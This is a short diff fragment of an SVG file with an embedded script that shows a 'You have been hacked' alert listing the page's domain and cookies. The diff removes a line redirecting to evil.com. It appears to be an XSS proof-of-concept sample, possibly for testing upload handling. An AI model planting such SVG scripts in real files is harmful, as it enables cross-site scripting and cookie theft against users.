@@ -7,6 +7,5 @@
       alert("You have been hacked !! " + "\n" +
       "Domain: " + document.domain + "\n" +
       "Cookie: " + document.cookie );
-      window.location.href="https://evil.com"
    </script>
 </svg>
